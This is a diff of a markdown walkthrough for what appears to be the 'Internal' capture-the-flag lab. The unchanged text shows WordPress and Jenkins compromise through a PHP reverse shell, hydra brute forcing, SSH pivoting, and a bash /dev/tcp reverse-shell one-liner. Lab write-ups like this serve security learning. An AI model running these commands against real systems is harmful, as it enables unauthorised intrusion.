@@ -1,6 +1,6 @@
 ## Scenario
 
->You have been assigned to a client that wants a penetration test conducted on an environment due to be released to production in three weeks.
+>You have been assigned to a client that wants a penetration test conducted on an environment due to be released to production in three weeks. 
 >
 > **Scope of Work**
 > 
@@ -50,15 +50,7 @@ Service detection performed. Please report any incorrect results at https://nmap
 Nmap done: 1 IP address (1 host up) scanned in 8.82 seconds
 ```
 
-**Breakdown:**
-
-- `sudo` runs Nmap with raw-socket access
-- `nmap` is the scanner
-- `10.114.168.23` is the target
-- `-sV` probes open ports for service and version information
-- `-sC` runs Nmap's default NSE scripts
-
-Only SSH (22) and HTTP (80) were open — nothing beyond what the default Apache page already suggested. Per the scope allowance, I pointed `internal.thm` at the target in my hosts file, since the scenario's vhost-based content would only be reachable under that hostname.
+Only SSH (22) and HTTP (80) were open—nothing beyond what the default Apache page already suggested. Per the scope allowance, I pointed `internal.thm` at the target in my hosts file, since the scenario's vhost-based content would only be reachable under that hostname.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -88,21 +80,13 @@ javascript              [Status: 301, Size: 317, Words: 20, Lines: 10, Duration:
 phpmyadmin              [Status: 301, Size: 317, Words: 20, Lines: 10, Duration: 34ms]
 ```
 
-**Breakdown:**
-
-- `ffuf` is the fuzzing tool
-- `-u http://internal.thm/FUZZ` sets the target URL, with `FUZZ` marking where each wordlist entry is substituted
-- `-w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-medium.txt` is the wordlist of candidate directory and file names
-- `-ic` ignores comments in the wordlist file
-- `-c` colours the output for readability
-
 Four directories turned up straight away: `wordpress`, `blog`, `javascript`, and `phpmyadmin`. I left the scan running in the background (it eventually completed against the full ~220,000-word list, finding only one further entry, `server-status`, returning a 403) and checked each of the four hits in the browser while it continued.
 
-`/wordpress/` resolved to a WordPress site named "Internal" that returned a 404 "page can't be found" — a WordPress install with no page at that path.
+`/wordpress/` resolved to a WordPress site named "Internal" that returned a 404 "page can't be found" (a WordPress install with no page at that path).
 
 ![The /wordpress/ directory resolves to a WordPress site named Internal returning a 404 page not found.](./img/internal-wordpress-404-page.png)
 
-`/blog/` resolved to a different front end of the same "Internal" WordPress site, this time with actual content — a single "Hello world!" post, the WordPress default first post.
+`/blog/` resolved to a different front end of the same "Internal" WordPress site, this time with actual content (a single "Hello world!" post, the WordPress default first post).
 
 ![The /blog/ directory shows the same WordPress site's default Hello World post.](./img/internal-blog-hello-world.png)
 
@@ -169,7 +153,7 @@ This failed, returning an authentication error from the database layer itself.
 
 ![phpMyAdmin rejects the WordPress credentials with a MySQL access denied error.](./img/internal-phpmyadmin-access-denied.png)
 
-Ruled out: the WordPress credentials don't carry over to phpMyAdmin's own login. I switched to attacking the WordPress admin panel directly instead, reached via the "Log in" link in the blog's own footer.
+The WordPress credentials don't seem to carry over to phpMyAdmin's own login. I switched to attacking the WordPress admin panel directly instead, reached via the "Log in" link in the blog's own footer.
 
 ![The blog's footer contains a Log In link to the WordPress admin panel.](./img/internal-blog-login-link.png)
 
@@ -181,7 +165,7 @@ I logged in with the cracked credentials and reached the admin dashboard.
 
 ![The cracked admin credentials are entered into the WordPress login form.](./img/internal-wp-login-filled.png)
 
-Confirmed: the login succeeded.
+The login succeeded.
 
 ![The WordPress admin dashboard confirms a successful login as admin.](./img/internal-wp-admin-dashboard.png)
 
@@ -193,7 +177,7 @@ With admin access to the WordPress dashboard, the fastest route to code executio
 
 I planned to replace the content of a 404 template file with a PHP reverse shell, since that file executes arbitrary PHP whenever it's requested and isn't something a normal visitor would need to see rendered correctly. 
 
-After restarting, I picked the Twenty Twenty theme's 404 template and replaced its contents with the pentestmonkey `php-reverse-shell`, with the `$ip` and `$port` variables set to my `tun0` address and listener port.
+After restarting (my VM crashed), I switched from Twenty Seventeen to the Twenty Twenty theme (an arbitrary choice, with no technical reason behind it), picked its 404 template and replaced its contents with the pentestmonkey `php-reverse-shell`, with the `$ip` and `$port` variables set to my `tun0` address and listener port.
 
 ![The Twenty Twenty theme's 404 Template is replaced with the pentestmonkey PHP reverse shell.](./img/internal-wp-404-reverse-shell.png)
 
@@ -202,7 +186,7 @@ $ip = '—REDACTED—';  // CHANGE THIS
 $port = 4444;       // CHANGE THIS
 ```
 
-I saved the change.
+Saved the changes.
 
 ![WordPress confirms the theme file was edited successfully.](./img/internal-wp-file-edited-success.png)
 
@@ -226,7 +210,7 @@ uid=33(www-data) gid=33(www-data) groups=33(www-data)
 $ 
 ```
 
-The shell connected as `www-data` — confirming that requesting the file executed the embedded PHP as the web server user, rather than returning it as plain text. I upgraded the shell for usability:
+The file appeared to have executed the embedded PHP as the web server user, as the shell connected as `www-data`. I upgraded the shell for usability:
 
 ```shell
 $ which python3
@@ -265,7 +249,7 @@ www-data@internal:/$ find / -type f -name "*.txt" 2>/dev/null | grep -i user
 /usr/share/doc/phpmyadmin/html/_sources/user.rst.txt
 ```
 
-None of these were the flag — they were all documentation or cloud-init boilerplate, confirmed by checking the phpMyAdmin one directly:
+None of these were the flag; they were all documentation or cloud-init boilerplate. 
 
 ```shell
 www-data@internal:/$ cat /usr/share/doc/phpmyadmin/html/_sources/user.txt
@@ -282,7 +266,7 @@ www-data@internal:/$ find / -type f -name "*.txt" 2>/dev/null | grep -i flag
 www-data@internal:/$ find / -type f -name "User.txt" 2>/dev/null
 ```
 
-Ruled out: there's no flag file reachable directly as `www-data`; the flag almost certainly sits in another user's home directory this account can't read into. I checked `sudo` access as a shortcut past that:
+No flag file seemed to be reachable directly as `www-data`; the flag almost certainly sits in another user's home directory this account can't read into. I checked `sudo` access as a shortcut past that:
 
 ```shell
 www-data@internal:/$ sudo -l
@@ -293,7 +277,7 @@ Sorry, try again.
 sudo: 1 incorrect password attempt
 ```
 
-I tried the WordPress admin password here, which was rejected. Dead end — `www-data` has no usable sudo access with that password. I checked `/etc/passwd` for other local accounts to target instead:
+I tried the WordPress admin password here, which was rejected, so the `sudo` route is off the table here. I checked `/etc/passwd` for other local accounts to target instead:
 
 ```shell
 www-data@internal:/$ cat /etc/passwd
@@ -326,7 +310,7 @@ Aubreanna needed these credentials for something later.  Let her know you have t
 aubreanna:bubb13guM!@#123
 ```
 
-Confirmed: a note file containing her plaintext credentials, `aubreanna:bubb13guM!@#123`. I switched user to her directly:
+This turned up a note file containing her plaintext credentials, `aubreanna:bubb13guM!@#123`. I switched user to her directly:
 
 ```shell
 www-data@internal:/$ su aubreanna 
@@ -342,7 +326,7 @@ aubreanna@internal:/$ sudo -l
 Sorry, user aubreanna may not run sudo on internal.
 ```
 
-This time the message is a permissions denial rather than a wrong password — ruled out: `aubreanna` genuinely has no sudo rights on this host at all, regardless of password. I went back to the flag search, now as her:
+`aubreanna` has no sudo rights at all. Before searching for other avenues to privesc, I decided to search for the user flag first. 
 
 ```shell
 aubreanna@internal:/$ find / -type f -name "*.txt" 2>/dev/null | grep -i user
@@ -362,7 +346,7 @@ aubreanna@internal:/$ cat /home/aubreanna/user.txt
 
 ## Root.txt
 
-I looked around her home directory for anything else useful:
+With that done, I decided to enumerate her home directory for anything else useful:
 
 ```shell
 aubreanna@internal:/$ cd ~
@@ -394,7 +378,7 @@ ens5: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 9001
 —SNIP—
 ```
 
-Confirmed: `docker0` at `172.17.0.1` places the Jenkins service in a Docker container's internal network, reachable only from inside this host — not directly from my attacker machine. To reach it, I used `aubreanna`'s SSH access as a pivot, local-port-forwarding my own port 8080 to the container's address:
+`docker0` at `172.17.0.1` places the Jenkins service in a Docker container's internal network, reachable only from inside this host (so not directly from my attacker machine). To reach it, I used `aubreanna`'s SSH access as a pivot, local-port-forwarding my own port 8080 to the container's address:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -411,6 +395,7 @@ aubreanna@internal:~$
 - `-L 8080:172.17.0.2:8080` sets up local port forwarding: connections to port 8080 on my own machine are tunnelled through this SSH session and delivered to `172.17.0.2:8080` as seen from the target host, letting me reach the otherwise-unreachable Docker container
 - `aubreanna@internal.thm` is the user and host to SSH into
 
+
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
 └─$ netstat -antp | grep 8080                                            
@@ -422,7 +407,7 @@ This confirmed the tunnel was up and listening locally. Visiting `localhost:8080
 
 ![The tunnelled Jenkins login page is reached at localhost:8080 via the SSH port forward.](./img/internal-jenkins-login-page.png)
 
-I tried several manual credential guesses — `admin:admin`, `admin:my2boys`, `aubreanna:bubb13guM!@#123`, `aubreanna:aubreanna`, and `jenkins:jenkins`. I captured one of these attempts with the browser's developer tools to see the request shape:
+I tried several manual credential guesses—`admin:admin`, `admin:my2boys`, `aubreanna:bubb13guM!@#123`, `aubreanna:aubreanna`, and `jenkins:jenkins`. I captured one of these attempts with the browser's developer tools to see the request shape:
 
 ![Browser developer tools capture the POST request headers for a Jenkins login attempt.](./img/internal-jenkins-login-request-headers.png)
 
@@ -436,10 +421,8 @@ With a confirmed username (`admin`) and knowledge of the exact login endpoint an
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
-└─$ for name in admin jenkins audreanna; do echo $name >> username.txt; done                                                                                                                  
+└─$ for name in admin jenkins aubreanna; do echo $name >> username.txt; done                                                                                                                  
 ```
-
-**Breakdown:** a shell `for` loop iterating over the three candidate usernames, appending each one as its own line to `username.txt` with `echo ... >> username.txt`.
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
@@ -447,7 +430,7 @@ With a confirmed username (`admin`) and knowledge of the exact login endpoint an
 
 admin
 jenkins
-audreanna
+aubreanna
 ```
 
 ```shell
@@ -457,16 +440,6 @@ audreanna
 [DATA] attacking http-post-form://localhost:8080/j_acegi_security_check:j_username=^USER^&j_password=^PASS^&from=%2F&Submit=Sign+in:Invalid username or password
 [8080][http-post-form] host: localhost   login: admin   password: spongebob
 ```
-
-**Breakdown:**
-
-- `hydra` is the brute-force login tool
-- `-L username.txt` supplies the list of candidate usernames
-- `-P /usr/share/wordlists/rockyou.txt` supplies the password wordlist
-- `localhost` is the target host (reached through the SSH tunnel)
-- `-s 8080` sets the target port
-- `http-post-form` selects the HTTP POST-form brute-force module
-- the quoted string is the module's own argument, in three colon-separated parts: the login endpoint path (`/j_acegi_security_check`), the POST body template with `^USER^`/`^PASS^` as substitution markers (matching the field names `j_username`/`j_password` seen in the captured request), and the string that identifies a failed login (`Invalid username or password`, matching the error text seen on screen)
 
 This found working credentials: `admin` / `spongebob`. I logged in and reached the Jenkins dashboard.
 
@@ -482,7 +455,7 @@ In the job's Build section, I added an "Execute shell" build step.
 
 I filled it with a bash reverse shell one-liner pointed at my own listener:
 
-![The Execute Shell build step is filled with a bash reverse shell one-liner pointed at the attacker's listener, with the listener IP redacted.](./img/internal-jenkins-reverse-shell-command.png)
+![The Execute Shell build step is filled with a bash reverse shell one-liner pointed at the attacker's listener.](./img/internal-jenkins-reverse-shell-command.png)
 
 ```shell
 bash -c 'bash -i >& /dev/tcp/—REDACTED—/1234 0>&1'
@@ -533,11 +506,6 @@ jenkins@jenkins:~/workspace/reverseShell$ stty rows 52 columns 236
 I looked around the Jenkins home directory for anything useful, and checked for sudo access:
 
 ```shell
-jenkins@jenkins:~$ pwd
-
-/var/jenkins_home/workspace/reverseShell
-
-jenkins@jenkins:~$ cd ~
 jenkins@jenkins:~$ ls
 
 com.cloudbees.hudson.plugins.folder.config.AbstractFolderConfiguration.xml  identity.key.enc  jobs  queue.xml  tini_pub.gpg  workflow-libs
@@ -551,7 +519,7 @@ jenkins@jenkins:~$ sudo -l
 bash: sudo: command not found
 ```
 
-Ruled out: `sudo` isn't even installed in this container, so that path is closed entirely. I searched the container's filesystem for any mention of "root", the same technique that had found `aubreanna`'s credentials earlier:
+`sudo` isn't even installed in this container, so that path is closed entirely. With the same technique that had found `aubreanna`'s credentials earlier, I searched the container's filesystem for any mention of "root":
 
 ```shell
 jenkins@jenkins:~$ grep -rnw / -e "root" 2>/dev/null
@@ -573,7 +541,7 @@ need access to the root user account.
 root:tr0ub13guM!@#123
 ```
 
-Confirmed: credentials for the outer host's `root` account, deliberately stashed inside the Jenkins container on the assumption that reaching it would be harder than reaching the host directly. I used them to SSH into the outer box as root:
+This uncovered `root`'s credentials. I used them to SSH into the outer box as root:
 
 ```shell
 ┌──(—REDACTED—㉿kali)-[~]
